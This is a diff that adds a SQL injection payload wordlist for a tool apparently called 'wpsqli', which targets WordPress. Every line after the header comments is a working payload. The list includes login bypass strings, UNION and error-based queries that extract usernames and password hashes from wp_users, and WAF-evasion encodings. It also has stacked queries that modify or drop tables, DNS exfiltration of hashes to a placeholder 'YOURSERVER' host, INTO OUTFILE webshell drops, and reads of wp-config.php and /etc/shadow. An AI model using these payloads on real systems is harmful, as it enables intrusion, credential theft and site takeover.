@@ -1,0 +1,243 @@
+# =============================================================================
+# wpsqli payload wordlist
+# =============================================================================
+# Categories are tagged with [TAG] comments so the loader can filter by type.
+# Use --wordlist wpsqli/wordlists/sqli_payloads.txt
+# Or filter: grep '\[BOOLEAN\]' sqli_payloads.txt
+# =============================================================================
+
+# [BASIC] Quote breakers + comment terminators
+'
+"
+`
+')
+")
+'))
+"))
+';
+";
+'-- -
+"-- -
+'#
+"#
+'/*
+'-- a
+\'
+\\
+
+# [BOOLEAN] Classic true/false pairs
+' OR '1'='1
+' OR '1'='1'-- -
+' OR '1'='1'#
+' OR 1=1-- -
+' OR 1=1#
+' OR 1=1/*
+" OR "1"="1
+" OR 1=1-- -
+') OR ('1'='1
+') OR 1=1-- -
+")) OR 1=1-- -
+' AND '1'='1
+' AND 1=1-- -
+' AND '1'='2
+' AND 1=2-- -
+admin'-- -
+admin'#
+admin'/*
+admin' OR '1'='1
+admin' OR 1=1-- -
+') OR ('a'='a
+1' OR '1'='1
+1) OR (1=1
+1)) OR ((1=1
+
+# [AUTH-BYPASS] Login form classics
+' OR ''='
+' OR 1 -- -
+" OR "" = "
+or 1=1
+or 1=1--
+or 1=1#
+or 1=1/*
+admin' --
+admin' #
+admin'/*
+' or 1=1 limit 1 -- -+
+'='
+'LIKE'
+'=0--+
+
+# [UNION] Column count discovery
+' UNION SELECT NULL-- -
+' UNION SELECT NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- -
+') UNION SELECT NULL-- -
+")) UNION SELECT NULL-- -
+
+# [UNION-ORDER] ORDER BY column count fallback
+' ORDER BY 1-- -
+' ORDER BY 2-- -
+' ORDER BY 3-- -
+' ORDER BY 5-- -
+' ORDER BY 10-- -
+' ORDER BY 20-- -
+' GROUP BY 1-- -
+' GROUP BY 5-- -
+
+# [UNION-DATA] UNION extraction templates
+' UNION SELECT version(),NULL-- -
+' UNION SELECT user(),database()-- -
+' UNION SELECT @@version,@@hostname-- -
+' UNION SELECT user_login,user_pass FROM wp_users-- -
+' UNION SELECT GROUP_CONCAT(user_login,0x3a,user_pass),NULL FROM wp_users-- -
+' UNION SELECT table_name,NULL FROM information_schema.tables WHERE table_schema=database()-- -
+' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='wp_users'-- -
+' UNION SELECT schema_name,NULL FROM information_schema.schemata-- -
+
+# [TIME] Time-based blind probes
+' AND SLEEP(5)-- -
+' AND SLEEP(5)#
+" AND SLEEP(5)-- -
+') AND SLEEP(5)-- -
+")) AND SLEEP(5)-- -
+' AND (SELECT SLEEP(5))-- -
+' AND IF(1=1,SLEEP(5),0)-- -
+' AND IF(1=2,SLEEP(5),0)-- -
+' OR SLEEP(5)-- -
+'; SELECT SLEEP(5)-- -
+' AND BENCHMARK(5000000,MD5('a'))-- -
+' AND BENCHMARK(10000000,SHA1('test'))-- -
+' AND (SELECT * FROM (SELECT(SLEEP(5)))a)-- -
+' AND ELT(1=1,SLEEP(5))-- -
+' AND MAKE_SET(1=1,SLEEP(5))-- -
+'XOR(SELECT(0)FROM(SELECT(SLEEP(5)))v)XOR'Z
+
+# [ERROR] Error-based payloads
+' AND extractvalue(1,concat(0x7e,version()))-- -
+' AND extractvalue(1,concat(0x7e,(SELECT user_login FROM wp_users LIMIT 1)))-- -
+' AND extractvalue(1,concat(0x7e,(SELECT user_pass FROM wp_users LIMIT 1)))-- -
+' AND updatexml(1,concat(0x7e,version()),1)-- -
+' AND updatexml(1,concat(0x7e,(SELECT GROUP_CONCAT(user_login,0x3a,user_pass) FROM wp_users)),1)-- -
+' AND updatexml(1,concat(0x7e,database(),0x7e),1)-- -
+' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)y)-- -
+' AND EXP(~(SELECT * FROM (SELECT version())x))-- -
+' AND GTID_SUBSET((SELECT version()),0)-- -
+' AND JSON_KEYS((SELECT CONVERT((SELECT version()) USING utf8)))-- -
+' AND ROW(1,1)>(SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND()*2))x FROM information_schema.tables GROUP BY x)-- -
+' PROCEDURE ANALYSE(EXTRACTVALUE(0,CONCAT(0x3a,version())),1)-- -
+' AND polygon((SELECT * FROM (SELECT * FROM (SELECT version())a)b))-- -
+
+# [STACKED] Stacked query (rare on MySQL/WP, useful on misconfigs)
+'; SELECT SLEEP(5)-- -
+'; SELECT @@version-- -
+'; INSERT INTO wp_users (user_login) VALUES ('test')-- -
+'; UPDATE wp_options SET option_value='hacked' WHERE option_name='blogname'-- -
+'; DROP TABLE temp-- -
+
+# [SECOND-ORDER] Stored payloads triggered later
+test' AND SLEEP(5)-- -@example.com
+admin' UNION SELECT 1,2,3-- -
+<script>'+UNION+SELECT+NULL-- -
+
+# [WAF-BYPASS] Encoding & comment tricks
+'/**/UNION/**/SELECT/**/NULL-- -
+'%20UNION%20SELECT%20NULL-- -
+'+UNION+SELECT+NULL-- -
+'%09UNION%09SELECT%09NULL-- -
+'%0aUNION%0aSELECT%0aNULL-- -
+'/*!UNION*//*!SELECT*/NULL-- -
+'/*!50000UNION*//*!50000SELECT*/NULL-- -
+'/*!12345UNION*/+/*!12345SELECT*/+1,2,3-- -
+'UnIoN/**/SeLeCt/**/NULL-- -
+'%55nion%20%53elect%20NULL-- -
+'%2575nion%2520select%2520null-- -
+%27%20OR%20%271%27%3D%271
+%2527%2520OR%25201%253D1
+'%00 UNION SELECT NULL-- -
+'%a0UNION%a0SELECT%a0NULL-- -
+
+# [WAF-BYPASS-KEYWORDS] Filter evasion
+' UnIoN sElEcT NULL-- -
+' UNI/**/ON SEL/**/ECT NULL-- -
+' /*!UNION*/ /*!SELECT*/ NULL-- -
+' uNiOn(SeLeCt(NULL))-- -
+' UNION/*!*/SELECT/*!*/NULL-- -
+' UNION ALL SELECT NULL-- -
+' UNION DISTINCT SELECT NULL-- -
+
+# [WAF-BYPASS-QUOTES] Hex-encoded strings
+' UNION SELECT 0x61646d696e-- -
+' UNION SELECT CHAR(97,100,109,105,110)-- -
+' UNION SELECT CONCAT(CHAR(97),CHAR(100))-- -
+' UNION SELECT 0x61646d696e,0x70617373-- -
+
+# [WAF-BYPASS-LOGIC] AND/OR alternatives
+' && 1=1-- -
+' && 1=2-- -
+' || 1=1-- -
+' XOR 1=1-- -
+' RLIKE 1-- -
+' DIV 1=1-- -
+
+# [WAF-BYPASS-EQUALS] Equality alternatives
+' OR 1 LIKE 1-- -
+' OR 1 RLIKE 1-- -
+' OR 1 REGEXP 1-- -
+' OR 1 BETWEEN 0 AND 2-- -
+' OR 1 IN (1)-- -
+' OR ASCII('a')=97-- -
+
+# [HPP] HTTP parameter pollution variants
+id=1&id=' UNION SELECT NULL-- -
+id=1' UNION/*&id=*/SELECT NULL-- -
+
+# [WP-ORDERBY] WordPress orderby vector (CVE-2017-1001000 lineage)
+&orderby=(SELECT (CASE WHEN (1=1) THEN 1 ELSE (SELECT 1 UNION SELECT 2) END))
+&orderby=IF(1=1,id,(SELECT 1 UNION SELECT 2))
+&orderby=(SELECT 1 FROM (SELECT SLEEP(5))a)
+&orderby=(SELECT IF(SUBSTRING(user_pass,1,1)='$',SLEEP(5),0) FROM wp_users)
+
+# [WP-META] WP meta_query injection patterns
+&meta_key=1' AND SLEEP(5)-- -
+&meta_value=1' UNION SELECT user_login FROM wp_users-- -
+&meta_compare=)+UNION+SELECT+NULL-- -
+
+# [WP-AJAX] AJAX action parameter injection
+&action=1' AND SLEEP(5)-- -
+&post_id=1' UNION SELECT user_login,user_pass FROM wp_users-- -
+&user_id=1' AND extractvalue(1,concat(0x7e,version()))-- -
+
+# [WP-REST] REST API parameter injection
+?include[]=1)+UNION+SELECT+NULL-- -
+?exclude[]=1)+AND+SLEEP(5)-- -
+?orderby=id,(SELECT SLEEP(5))
+?per_page=1)+UNION+SELECT+NULL-- -
+
+# [OOB] Out-of-band exfil (DNS-based, replace YOURSERVER)
+' AND LOAD_FILE(CONCAT('\\\\',version(),'.YOURSERVER.tld\\share'))-- -
+' UNION SELECT LOAD_FILE(CONCAT('\\\\',user(),'.YOURSERVER.tld\\a'))-- -
+' AND (SELECT 1 FROM (SELECT LOAD_FILE(CONCAT('\\\\',(SELECT user_pass FROM wp_users LIMIT 1),'.YOURSERVER.tld\\x')))a)-- -
+
+# [FILE-WRITE] INTO OUTFILE webshell drop (requires FILE privilege)
+' UNION SELECT '<?php system($_GET[0]);?>',NULL INTO OUTFILE '/var/www/html/wp-content/uploads/s.php'-- -
+' UNION SELECT '<?php eval($_POST[\"x\"]);?>' INTO OUTFILE '/tmp/sh.php'-- -
+' UNION SELECT 0x3c3f706870206576616c28245f504f53545b22785d293b3f3e INTO OUTFILE '/var/www/html/x.php'-- -
+
+# [FILE-READ] LOAD_FILE for config disclosure
+' UNION SELECT LOAD_FILE('/var/www/html/wp-config.php'),NULL-- -
+' UNION SELECT LOAD_FILE('/etc/passwd'),NULL-- -
+' UNION SELECT LOAD_FILE('/etc/shadow'),NULL-- -
+' UNION SELECT LOAD_FILE(0x2f6574632f706173737764),NULL-- -
+
+# [PRIV-CHECK] Privilege fingerprinting
+' UNION SELECT GROUP_CONCAT(privilege_type),NULL FROM information_schema.user_privileges-- -
+' UNION SELECT current_user(),@@hostname-- -
+' UNION SELECT @@datadir,@@basedir-- -
+' UNION SELECT @@version_compile_os,@@version_compile_machine-- -
